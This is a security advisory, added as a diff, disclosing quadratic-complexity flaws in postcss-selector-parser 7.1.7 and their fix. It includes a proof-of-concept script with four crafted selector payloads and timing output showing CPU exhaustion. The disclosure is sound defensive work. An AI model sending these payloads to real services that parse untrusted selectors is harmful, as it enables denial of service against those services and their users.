@@ -1,0 +1,53 @@
+postcss-selector-parser: Quadratic complexity in selector parsing allows CPU exhaustion
+
+### Summary
+
+Four code paths made selector parsing quadratic, so a crafted selector of tens of kilobytes can occupy a CPU core for seconds (a 48 KB selector takes about 21 s). Only services that parse untrusted selectors synchronously are exposed. Build-time use on trusted CSS is not affected.
+
+### Details
+
+Each of these paths does work proportional to accumulated state for every element of the selector. Links point to the code as of 7.1.7.
+
+1. **Whole-word regex run once per `.` index, in `splitWord()`** ([src/parser.js#L1005](https://github.com/postcss/postcss-selector-parser/blob/7.1.7/src/parser.js#L1005)). `/^\d+\.\d+%$/` is tested against the whole word for every `.`, and it backtracks across a leading run of digits.
+2. **Comment-only check in `space()`** ([src/parser.js#L936](https://github.com/postcss/postcss-selector-parser/blob/7.1.7/src/parser.js#L936)). `every()` scans all nodes of the selector for each space token and never short-circuits when the selector only holds comments.
+3. **Parenthesis groups appended one at a time** ([src/parser.js#L872](https://github.com/postcss/postcss-selector-parser/blob/7.1.7/src/parser.js#L872), [src/selectors/node.js#L95](https://github.com/postcss/postcss-selector-parser/blob/7.1.7/src/selectors/node.js#L95)). Each group after a node reassigns its growing value, and the value setter of class and attribute nodes escapes the whole value every time.
+4. **Backtracking in `cssesc` on runs of backslashes** ([src/selectors/namespace.js#L18](https://github.com/postcss/postcss-selector-parser/blob/7.1.7/src/selectors/namespace.js#L18)). Namespaces are escaped while parsing, and the regular expression `cssesc` uses to remove redundant spaces is quadratic on long runs of backslashes.
+
+The nesting depth of these selectors is 0, so `maxNestingDepth` does not apply. Paths 1 and 2 were reported by Zachariah Mithani. Paths 3 and 4 were found while fixing them.
+
+The fix makes all four paths linear. The `cssesc` dependency is replaced by an internal copy with a linear implementation of that step, and its output is unchanged.
+
+### Proof of concept
+
+```js
+// npm install postcss-selector-parser@7.1.7
+const parser = require("postcss-selector-parser");
+
+const payloads = {
+  "digits then classes": "1".repeat(40000) + ".a".repeat(40000),
+  "comment-only": "/**/ ".repeat(40000),
+  "parenthesis groups": ".a" + "( )".repeat(16000),
+  "backslash namespace": "\\".repeat(16000) + "|a",
+};
+
+for (const [name, selector] of Object.entries(payloads)) {
+  const start = Date.now();
+  parser().astSync(selector);
+  console.log(`${name}: ${selector.length} bytes, ${Date.now() - start} ms`);
+}
+```
+
+On 7.1.7 (Node 26, macOS):
+
+```
+digits then classes: 120000 bytes, 4648 ms
+comment-only: 200000 bytes, 1161 ms
+parenthesis groups: 48002 bytes, 21076 ms
+backslash namespace: 16002 bytes, 3568 ms
+```
+
+Doubling the input multiplies the time by about four. On the patched versions each payload takes a few milliseconds.
+
+### Impact
+
+Denial of service through CPU exhaustion (CWE-407, CWE-1333). Parsing is synchronous, so a single crafted selector blocks the thread until it completes. Services that parse attacker-supplied selectors synchronously in a request path are impacted, for example CSS sanitizers, CSS-in-JS services and online playgrounds. Build tools processing trusted CSS are not impacted. There is no impact on confidentiality or integrity. If you cannot upgrade, cap the length of selectors accepted from untrusted sources before parsing.
